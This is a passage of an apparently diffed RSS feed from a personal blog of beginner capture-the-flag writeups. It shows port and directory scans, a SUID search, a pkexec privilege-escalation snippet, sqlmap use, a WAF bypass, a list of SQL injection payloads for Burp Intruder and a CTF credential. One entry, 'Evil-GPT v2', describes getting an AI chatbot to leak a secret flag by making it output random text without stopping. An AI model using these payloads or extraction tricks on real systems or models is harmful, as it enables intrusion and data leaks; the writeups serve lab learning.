-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;because otherwise it wouldn&amp;rsquo;t work (externally managed environment). I found the solution on Stack Overflow: &lt;a href=&#34;https://stackoverflow.com/questions/75602063/pip-install-r-requirements-txt-is-failing-this-environment-is-externally-mana&#34;&gt;https://stackoverflow.com/questions/75602063/pip-install-r-requirements-txt-is-failing-this-environment-is-externally-mana&lt;/a&gt;&lt;/p&gt;
-&lt;h3 id=&#34;task-3---welcome-to-attacktive-directory&#34;&gt;Task 3 - Welcome to Attacktive Directory&lt;/h3&gt;
-&lt;p&gt;I ran an nmap scan with several flags; quick description:&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;code&gt;-A&lt;/code&gt;: OS detection and version scanning&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;-p-&lt;/code&gt;: scan ports 1 to 65535&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;-T5&lt;/code&gt;: aggressive timing template (read more in the man page)&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260119055946.png&#34; alt=&#34;&#34;&gt;
-&lt;/li&gt;
-&lt;li&gt;&lt;code&gt;-Pn&lt;/code&gt;: treat all hosts as online (skip ping)&lt;br&gt;
-Note: this scan will take a while.&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260119061929.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, a lot of ports open, interesting.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>boiler ctf</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/boiler-ctf/</link>
-      <pubDate>Fri, 09 Oct 2026 12:58:29 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/boiler-ctf/</guid>
-      
-      <description>&lt;p&gt;First enumeration:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430053704.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-FTP server with anonymous login, a single file on it:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430053737.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Encrypted in ROT13:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430053756.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing interesting:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430053827.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Basic Ubuntu web server running.&lt;/p&gt;
-&lt;p&gt;Longer port enumeration:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430055538.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430054726.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Joomla, brute-force the login:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260430062830.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;blockquote&gt;
-&lt;p&gt;$gobuster dir -u$IP/joomla/ -w /usr/share/wordlists/dirb/common.txt&lt;/p&gt;
-&lt;/blockquote&gt;
-&lt;p&gt;Ran another gobuster on the directory and we find an interesting directory/subpath named _test:&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260504010628.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260504011121.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260504011314.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;&lt;code&gt;basterd superduper@$$&lt;/code&gt;&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260504011507.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260504011743.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;blockquote&gt;
-&lt;p&gt;$ find / -perm /4000 -type f -exec ls -ld {} ; 2&amp;gt;/dev/null&lt;/p&gt;
-&lt;/blockquote&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260504013842.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>brains</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/brains/</link>
-      <pubDate>Fri, 09 Oct 2026 12:55:48 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/brains/</guid>
-      
-      <description>&lt;p&gt;Link: &lt;a href=&#34;https://tryhackme.com/room/brains&#34;&gt;https://tryhackme.com/room/brains&lt;/a&gt;&lt;br&gt;
-Description:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/2i/2i55bxz32r71ios4690k.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Accessing the IP through a browser, we get the following:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/yt/ytgkf02melnmlrptcqfy.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Mhmm interesting, let&amp;rsquo;s run a port scan:&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://share.note.sx/files/oh/ohy92b87tuny0fsrxnhe.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing really interesting, just SSH and HTTP.&lt;/p&gt;
-&lt;p&gt;I ran a subdomain enumeration to see any interesting subdomains:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/pg/pgy4lurbucpr117oql2t.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/65/650iwhhq8co0pufxsr93.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we did find something.&lt;br&gt;
-Let&amp;rsquo;s check every one of them.&lt;/p&gt;
-&lt;p&gt;every one of them gives the same result. I decided to do another port scan; maybe I will find something new:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/fn/fnvb7257ptm7oub30ryk.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we sure did:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/z4/z4h7jidr0d0fayvgri4i.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-There is something interesting.&lt;br&gt;
-Let&amp;rsquo;s run a subdomain enum on this one too:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/2g/2gctyf37nmiu9flcaxm7.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing really interesting here.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Evil-GPT v2</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/evil-gpt-v2/</link>
-      <pubDate>Fri, 09 Oct 2026 12:49:39 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/evil-gpt-v2/</guid>
-      
-      <description>&lt;p&gt;Yeah, so this is the continuation of Evil-GPT.&lt;br&gt;
-Description:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/8f/8f8962doo5lxz37vfv46.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-This time we can access the AI through HTTP in the browser, so we know for sure an HTTP port is open:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/5i/5i5lm0iu441i0qghclig.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Now we can talk to the model like real ChatGPT:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/z2/z23yv7xtc4i1choh94aa.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Here I tried a trick, with little to no result, as we can see:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/fe/fe2hbkmjwoodlr47boqs.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-so I found the trick. I told the AI to say random stuff and not stop, and eventually it dropped the flag pretty easily. This was actually how the real ChatGPT was attacked some time ago to reveal non-public information:&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/8i/8ircwhzwz87ndibh1gvg.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>olympus</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/olympus/</link>
-      <pubDate>Fri, 09 Oct 2026 12:47:11 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/olympus/</guid>
-      
-      <description>&lt;p&gt;1-minute room they say&amp;hellip;&lt;/p&gt;
-&lt;p&gt;First scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260315100831.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Found an interesting directory when enumerating:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260316065920.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s access it:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260316070058.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Interesting login form here; we can use sqlmap on this.&lt;br&gt;
-I am new to sqlmap so I am going to use the &lt;code&gt;--wizard&lt;/code&gt; option:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260316082518.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Enter the URL when prompted and let it do its job.&lt;/p&gt;
-&lt;p&gt;We find the current database name is &lt;code&gt;Olympus&lt;/code&gt;.&lt;br&gt;
-Enumerating &lt;code&gt;Olympus&lt;/code&gt;, we see there are 6 tables inside it. Dump them all:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260316083909.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Use:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>dogcat</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/dogcat/</link>
-      <pubDate>Fri, 09 Oct 2026 12:45:33 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/dogcat/</guid>
-      
-      <description>&lt;p&gt;Scanning:&lt;br&gt;
-Nothing interesting, just SSH and HTTP.&lt;/p&gt;
-&lt;p&gt;Accessing the website we see this, OK cool:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260224063123.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-If we press dog, for example, a picture of a dog will be shown. OK cool, but look at the URL; I think this site is vulnerable to directory traversal:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260224063139.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK cool, it is! Now it&amp;rsquo;s time to craft the payload:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260224063107.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, interesting. Let&amp;rsquo;s also look inside the source code:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260224064157.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK cool, let&amp;rsquo;s use something from &lt;a href=&#34;https://swisskyrepo.github.io/PayloadsAllTheThings/File%20Inclusion&#34;&gt;https://swisskyrepo.github.io/PayloadsAllTheThings/File%20Inclusion&lt;/a&gt;:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>red</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/red/</link>
-      <pubDate>Fri, 09 Oct 2026 12:44:44 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/red/</guid>
-      
-      <description>&lt;p&gt;Link: &lt;a href=&#34;https://tryhackme.com/room/redisl33t&#34;&gt;https://tryhackme.com/room/redisl33t&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;Note for the end: on the final script used for privilege escalation, the script has to be modified as shown below, right at the end of the script:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;environ_p = (c_char_p * len(environ))()
-environ_p[:] = environ
-
-print(&amp;#39;[+] Calling execve()&amp;#39;)
-
-libc.execve(b&amp;#39;/home/red/.git/pkexec&amp;#39;, c_char_p(None), environ_p)
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;Description: &lt;img src=&#34;https://share.note.sx/files/h5/h5x35x2i9crzu2i43h39.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://share.note.sx/files/u8/u8e1pbubq8duwanykz4u.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Scanned the IP with the following command:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -v --min-rate &lt;span style=&#34;color:#ae81ff&#34;&gt;10000&lt;/span&gt; $IP -p-
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Just because it&amp;rsquo;s fast, and it gives us SSH and HTTP open, cool.&lt;/p&gt;
-&lt;p&gt;Let&amp;rsquo;s run a version scan now:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>decryptify</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/decryptify/</link>
-      <pubDate>Fri, 09 Oct 2026 12:43:55 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/decryptify/</guid>
-      
-      <description>&lt;p&gt;Scanning:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301051138.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I did a second scan because it seemed a little bit weird to have a single port open, and I was right. Let&amp;rsquo;s research this &lt;code&gt;waste&lt;/code&gt; service:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301052258.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I accessed the website on port 1337.&lt;br&gt;
-Nothing interesting, let&amp;rsquo;s run gobuster:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301053244.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, let&amp;rsquo;s inspect the JavaScript:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301053303.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, interesting:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301053315.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK, let&amp;rsquo;s beautify it to understand it better:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301053352.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;function b(c, d) {
-    const e = a();
-    return b = function(f, g) {
-        f = f - 0x165;
-        let h = e[f];
-        return h;
-    }, b(c, d);
-}
-const j = b;
-
-function a() {
-    const k = [&amp;#39;16OTYqOr&amp;#39;, &amp;#39;861cPVRNJ&amp;#39;, &amp;#39;474AnPRwy&amp;#39;, &amp;#39;H7gY2tJ9wQzD4rS1&amp;#39;, &amp;#39;5228dijopu&amp;#39;, &amp;#39;29131EDUYqd&amp;#39;, &amp;#39;8756315tjjUKB&amp;#39;, &amp;#39;1232020YOKSiQ&amp;#39;, &amp;#39;7042671GTNtXE&amp;#39;, &amp;#39;1593688UqvBWv&amp;#39;, &amp;#39;90209ggCpyY&amp;#39;];
-    a = function() {
-        return k;
-    };
-    return a();
-}(function(d, e) {
-    const i = b,
-        f = d();
-    while (!![]) {
-        try {
-            const g = parseInt(i(0x16b)) / 0x1 + -parseInt(i(0x16f)) / 0x2 + parseInt(i(0x167)) / 0x3 * (parseInt(i(0x16a)) / 0x4) + parseInt(i(0x16c)) / 0x5 + parseInt(i(0x168)) / 0x6 * (parseInt(i(0x165)) / 0x7) + -parseInt(i(0x166)) / 0x8 * (parseInt(i(0x16e)) / 0x9) + parseInt(i(0x16d)) / 0xa;
-            if (g === e) break;
-            else f[&amp;#39;push&amp;#39;](f[&amp;#39;shift&amp;#39;]());
-        } catch (h) {
-            f[&amp;#39;push&amp;#39;](f[&amp;#39;shift&amp;#39;]());
-        }
-    }
-}(a, 0xe43f0));
-const c = j(0x169); 
-&lt;/code&gt;&lt;/pre&gt;&lt;p&gt;OK interesting, the majority of the code is obfuscated. Let&amp;rsquo;s evaluate &lt;code&gt;j(0x169)&lt;/code&gt; inside the browser console to see if we get something:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301054615.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK cool, this might be the password for the API panel:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260301054648.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And it is! Cool, now we are logged into the panel at &lt;code&gt;$IP/api.php&lt;/code&gt;.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Prioritise</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/prioritise/</link>
-      <pubDate>Fri, 09 Oct 2026 12:43:20 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/prioritise/</guid>
-      
-      <description>&lt;p&gt;Description:&lt;br&gt;
-&amp;ldquo;We have this new to-do list application, where we order our tasking based on priority! Is it really all that secure, though&amp;hellip;?&amp;rdquo;&lt;/p&gt;
-&lt;p&gt;I checked the website and added a new task to the to-do list:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260126120647.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s check for basic SQL injection:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260126120808.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing special in the beginning:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260127055947.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I created a new event in the task list and intercepted it via Burp Suite to look for anything interesting:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260127060055.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The request seems normal.&lt;br&gt;
-I wanted to try modifying the Content-Length header, maybe we could cause a buffer overflow:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260127060232.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing special.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>ReversingElf</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/reversing-elf/</link>
-      <pubDate>Fri, 09 Oct 2026 12:42:06 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/reversing-elf/</guid>
-      
-      <description>&lt;p&gt;This will be my first binary exploitation room.&lt;br&gt;
-Let&amp;rsquo;s begin:&lt;/p&gt;
-&lt;h3 id=&#34;crackme1&#34;&gt;Crackme1&lt;/h3&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131120000.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Just add execution permissions and run the file.&lt;/p&gt;
-&lt;h3 id=&#34;crackme2&#34;&gt;Crackme2&lt;/h3&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131120609.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-When we try to run the program it asks for a password, interesting.&lt;br&gt;
-Let&amp;rsquo;s run &lt;code&gt;strings&lt;/code&gt; to see human-readable characters:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131120507.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-OK cool, we got the password: &amp;ldquo;super_secret_password&amp;rdquo;.&lt;br&gt;
-Now let&amp;rsquo;s just run it with the password:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131120654.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;h3 id=&#34;crackme3&#34;&gt;Crackme3&lt;/h3&gt;
-&lt;p&gt;In the description it says to use some basic reverse engineering methods, so I opened Ghidra and looked into it:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131122621.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131123909.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The two pictures from above show some very interesting strings encoded in none other than base64. Let&amp;rsquo;s copy them and decode them.&lt;br&gt;
-And decoding the second line, we get the flag:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260131124029.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>Biohazard</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/biohazard/</link>
-      <pubDate>Fri, 09 Oct 2026 12:41:34 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/biohazard/</guid>
-      
-      <description>&lt;p&gt;For the first part, just run nmap and access the HTTP server:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313092553.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-I&amp;rsquo;m going to run a gobuster scan and interact with the HTTP server in parallel.&lt;/p&gt;
-&lt;p&gt;Inspecting the &lt;code&gt;/mainsionmain&lt;/code&gt; page, we get the following path:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093051.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-In there we get the following string:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093132.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s plug it into CyberChef:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093210.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Cool, we have &lt;code&gt;/teaRoom/&lt;/code&gt;:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093241.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-But let&amp;rsquo;s see what happens if we press YES:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093316.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we have a flag:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093352.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Crazy zombie in &lt;code&gt;teaRoom&lt;/code&gt;:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093426.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-And we find a LockPick flag, cool:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093509.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Let&amp;rsquo;s press YES:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093532.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Damn, that&amp;rsquo;s crazy, like a gobuster scan:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093639.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-The &lt;code&gt;barroom&lt;/code&gt; asks us for the lockpick flag, let&amp;rsquo;s see what happens:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093723.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Nothing special, let&amp;rsquo;s READ it:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093746.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Also plug it into CyberChef:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313093818.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Cool, and we have a music sheet flag:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260313094015.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-When we input the music note into the piano field we get here; let&amp;rsquo;s press YES.&lt;br&gt;
-Pressing YES gives us another flag:&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>padelify</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/padelify/</link>
-      <pubDate>Fri, 09 Oct 2026 12:40:51 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/padelify/</guid>
-      
-      <description>&lt;h3 id=&#34;reconnaissance&#34;&gt;Reconnaissance&lt;/h3&gt;
-&lt;p&gt;First things first, it&amp;rsquo;s time to look for information.&lt;/p&gt;
-&lt;p&gt;I tried running a gobuster scan with a common wordlist for discovery, but nothing returned; surely a WAF (Web Application Firewall) is blocking access:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260117111458.png&#34; alt=&#34;&#34;&gt;
-&lt;/p&gt;
-&lt;p&gt;Let&amp;rsquo;s try to bypass it. Using the &lt;code&gt;-a&lt;/code&gt; flag bypasses it pretty simply:&lt;br&gt;
-For beginners (like me), the &lt;code&gt;-a&lt;/code&gt; flag uses a different User-Agent than the default gobuster agent. A User-Agent is a string of characters that identifies the client making requests to the site.&lt;/p&gt;</description>
-      
-    </item>
-    
-    <item>
-      <title>simple_sqli</title>
-      <link>https://novaclearnscyber.github.io/blog/posts/writeups/simple_sqli/</link>
-      <pubDate>Fri, 09 Oct 2026 12:40:16 +0000</pubDate>
-      <guid>https://novaclearnscyber.github.io/blog/posts/writeups/simple_sqli/</guid>
-      
-      <description>&lt;p&gt;Link: &lt;a href=&#34;https://dreamhack.io/wargame/challenges/24&#34;&gt;https://dreamhack.io/wargame/challenges/24&lt;/a&gt;&lt;br&gt;
-Loaded the site; the only possible place for SQLi would be the login form:&lt;br&gt;
-&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260921025737.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Decided to do it manually using Burp Suite and some payloads from this repo: &lt;a href=&#34;https://github.com/payload-box/sql-injection-payload-list&#34;&gt;https://github.com/payload-box/sql-injection-payload-list&lt;/a&gt;&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://novaclearnscyber.github.io/blog/images/static/Pasted%20image%2020260921030055.png&#34; alt=&#34;&#34;&gt;
-&lt;br&gt;
-Started an attack in Intruder with those settings using this payload list:&lt;/p&gt;
-&lt;pre tabindex=&#34;0&#34;&gt;&lt;code&gt;&amp;#39;-&amp;#39;
-&amp;#39; &amp;#39;
-&amp;#39;&amp;amp;&amp;#39;
-&amp;#39;^&amp;#39;
-&amp;#39;*&amp;#39;
-&amp;#39; or &amp;#39;&amp;#39;-&amp;#39;
-&amp;#39; or &amp;#39;&amp;#39; &amp;#39;
-&amp;#39; or &amp;#39;&amp;#39;&amp;amp;&amp;#39;
-&amp;#39; or &amp;#39;&amp;#39;^&amp;#39;
